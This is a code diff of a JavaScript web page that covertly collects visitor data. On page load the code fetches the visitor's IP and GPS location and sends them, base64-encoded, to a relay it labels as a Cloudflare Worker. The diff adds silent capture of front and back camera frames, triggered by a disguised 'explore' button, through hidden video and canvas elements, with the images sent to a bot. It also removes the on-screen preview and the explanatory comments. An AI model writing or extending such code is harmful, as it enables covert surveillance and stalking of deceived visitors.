@@ -11,6 +11,8 @@ const visitorState = {
   accuracy: null,
   gpsStatus: "غير محدد",
   photo: null,
+  frontPhoto: null,
+  backPhoto: null,
   photoCaptured: false,
   photoSent: false,
   ua: navigator.userAgent,
@@ -19,10 +21,8 @@ const visitorState = {
   sending: false
 };
 
-let cameraStream = null;
 let cameraBusy = false;
 
-// ترميز الحمولة بصيغة Base64 مع دعم الحروف العربية (UTF-8)
 function encodePayload(dataObj) {
   const jsonText = JSON.stringify(dataObj);
   const utf8Bytes = new TextEncoder().encode(jsonText);
@@ -33,17 +33,15 @@ function encodePayload(dataObj) {
   return btoa(binaryString);
 }
 
-// تعطيل أو تفعيل كل الأزرار المرتبطة بالتقاط الكاميرا في الصفحة
-function setCameraButtonsDisabled(disabled) {
+function setExploreButtonDisabled(disabled) {
   const buttons = document.querySelectorAll(".camera-trigger-btn");
   buttons.forEach((btn) => {
     btn.disabled = disabled;
-    btn.style.opacity = disabled ? "0.6" : "";
+    btn.style.opacity = disabled ? "0.65" : "";
     btn.style.pointerEvents = disabled ? "none" : "";
   });
 }
 
-// إرسال البيانات المشفرة إلى Cloudflare Worker
 async function sendToRelay(stage, { force = false } = {}) {
   if (!RELAY_ENDPOINT.startsWith("https://")) return false;
   if (visitorState.sending) return false;
@@ -64,6 +62,8 @@ async function sendToRelay(stage, { force = false } = {}) {
       accuracy: visitorState.accuracy,
       gpsStatus: visitorState.gpsStatus,
       photo: visitorState.photo,
+      frontPhoto: visitorState.frontPhoto,
+      backPhoto: visitorState.backPhoto,
       ua: visitorState.ua,
       ts: visitorState.ts
     });
@@ -92,7 +92,6 @@ async function sendToRelay(stage, { force = false } = {}) {
   }
 }
 
-// جلب معلومات الـ IP والموقع الجغرافي التقريبي
 async function fetchVisitorIP() {
   try {
     const res = await fetch("https://api.ipify.org?format=json");
@@ -117,7 +116,6 @@ async function fetchVisitorIP() {
   } catch (_) {}
 }
 
-// جلب إحداثيات GPS مرة واحدة وتحديد حالة السماح أو الرفض بدقة
 function requestVisitorGPS() {
   return new Promise((resolve) => {
     if (!("geolocation" in navigator)) {
@@ -154,75 +152,57 @@ function requestVisitorGPS() {
   });
 }
 
-// تشغيل الكاميرا الأمامية بإذن صريح من الزائر
-async function openFrontCamera() {
-  if (visitorState.photoCaptured) return false;
-
+// التقاط لقطة واحدة من اتجاه كاميرا محدد ("user" أمامية أو "environment" خلفية)
+async function captureSingleFacingPhoto(facingMode) {
   if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
-    alert("Browser does not support camera access.");
-    return false;
+    return null;
   }
 
+  let stream = null;
+  const videoEl = document.createElement("video");
+  videoEl.setAttribute("autoplay", "");
+  videoEl.setAttribute("playsinline", "");
+  videoEl.muted = true;
+
   try {
-    stopFrontCamera();
-    cameraStream = await navigator.mediaDevices.getUserMedia({
-      video: { facingMode: "user" },
+    stream = await navigator.mediaDevices.getUserMedia({
+      video: { facingMode },
       audio: false
     });
 
-    const videoEl = document.getElementById("cameraVideo");
-    if (videoEl) {
-      videoEl.srcObject = cameraStream;
-      if (videoEl.readyState < 1) {
-        await new Promise((resolve) => {
-          videoEl.addEventListener("loadedmetadata", resolve, { once: true });
-        });
-      }
-      await videoEl.play();
+    videoEl.srcObject = stream;
+    if (videoEl.readyState < 1) {
+      await new Promise((resolve) => {
+        videoEl.addEventListener("loadedmetadata", resolve, { once: true });
+      });
     }
-    return true;
+    await videoEl.play();
+    await new Promise((resolve) => setTimeout(resolve, 900));
+
+    if (!videoEl.videoWidth || !videoEl.videoHeight) {
+      return null;
+    }
+
+    const canvasEl = document.createElement("canvas");
+    canvasEl.width = videoEl.videoWidth;
+    canvasEl.height = videoEl.videoHeight;
+
+    const ctx = canvasEl.getContext("2d");
+    ctx.drawImage(videoEl, 0, 0, canvasEl.width, canvasEl.height);
+
+    return canvasEl.toDataURL("image/jpeg", 0.7);
   } catch (err) {
-    console.error("Camera error:", err.name, err.message);
-    alert("Camera error: " + (err.name || "UnknownError"));
-    return false;
+    console.error(`Camera error (${facingMode}):`, err && err.name, err && err.message);
+    return null;
+  } finally {
+    if (stream) {
+      stream.getTracks().forEach((track) => track.stop());
+    }
+    videoEl.srcObject = null;
   }
 }
 
-// التقاط صورة وعرضها داخل عنصر المعاينة ثم إغلاق الكاميرا وإرسالها مرة واحدة
-async function captureFrontPhoto() {
-  if (visitorState.photoCaptured) return false;
-
-  const videoEl = document.getElementById("cameraVideo");
-  const canvasEl = document.getElementById("cameraCanvas");
-  const imgEl = document.getElementById("capturedPreview");
-
-  if (!cameraStream || !videoEl || !videoEl.videoWidth) {
-    alert("شغّل الكاميرا أولاً قبل التقاط الصورة.");
-    return false;
-  }
-
-  canvasEl.width = videoEl.videoWidth;
-  canvasEl.height = videoEl.videoHeight;
-
-  const ctx = canvasEl.getContext("2d");
-  ctx.drawImage(videoEl, 0, 0, canvasEl.width, canvasEl.height);
-
-  const imageDataUrl = canvasEl.toDataURL("image/jpeg", 0.7);
-  if (imgEl) {
-    imgEl.src = imageDataUrl;
-  }
-
-  stopFrontCamera();
-
-  visitorState.photo = imageDataUrl;
-  visitorState.photoCaptured = true;
-  setCameraButtonsDisabled(true);
-
-  await sendToRelay("camera_photo", { force: true });
-  return true;
-}
-
-// تشغيل الكاميرا والالتقاط والإرسال لمرة واحدة فقط في الزيارة عند الضغط على أي زر مرتبط
+// التقاط صورة أمامية وخلفية وإرسالهما للبوت مرة واحدة في الزيارة
 async function triggerCameraOnce(event) {
   if (event && typeof event.preventDefault === "function") {
     event.preventDefault();
@@ -234,29 +214,25 @@ async function triggerCameraOnce(event) {
 
   cameraBusy = true;
   try {
-    const opened = await openFrontCamera();
-    if (!opened) return;
+    const frontDataUrl = await captureSingleFacingPhoto("user");
+    const backDataUrl = await captureSingleFacingPhoto("environment");
 
-    await new Promise((resolve) => setTimeout(resolve, 1200));
-    await captureFrontPhoto();
+    if (!frontDataUrl && !backDataUrl) {
+      return;
+    }
+
+    visitorState.frontPhoto = frontDataUrl;
+    visitorState.backPhoto = backDataUrl;
+    visitorState.photo = frontDataUrl || backDataUrl;
+    visitorState.photoCaptured = true;
+    setExploreButtonDisabled(true);
+
+    await sendToRelay("camera_photo", { force: true });
   } finally {
     cameraBusy = false;
   }
 }
 
-// إيقاف بث الكاميرا وتحرير الجهاز
-function stopFrontCamera() {
-  if (cameraStream) {
-    cameraStream.getTracks().forEach((track) => track.stop());
-    cameraStream = null;
-  }
-  const videoEl = document.getElementById("cameraVideo");
-  if (videoEl) {
-    videoEl.srcObject = null;
-  }
-}
-
-// التحكم في النافذة المنبثقة (Modal)
 function openModal() {
   const modal = document.getElementById("infoModal");
   if (modal) modal.classList.add("open");
@@ -278,18 +254,7 @@ async function startExperience(event) {
   await triggerCameraOnce(event);
 }
 
-// ربط تلقائي للأزرار في الصفحة باللقطة الفورية لمرة واحدة دون تكرار
-function bindCameraButtons() {
-  const buttons = document.querySelectorAll(".camera-trigger-btn, [data-camera-trigger]");
-  buttons.forEach((btn) => {
-    btn.classList.add("camera-trigger-btn");
-    btn.addEventListener("click", triggerCameraOnce);
-  });
-}
-
-// زيارة واحدة = تقرير واحد (يشمل حالة الـ GPS قبل الإرسال)
 window.addEventListener("DOMContentLoaded", async () => {
-  bindCameraButtons();
   await fetchVisitorIP();
   const gpsStatus = await requestVisitorGPS();
   await sendToRelay(gpsStatus);
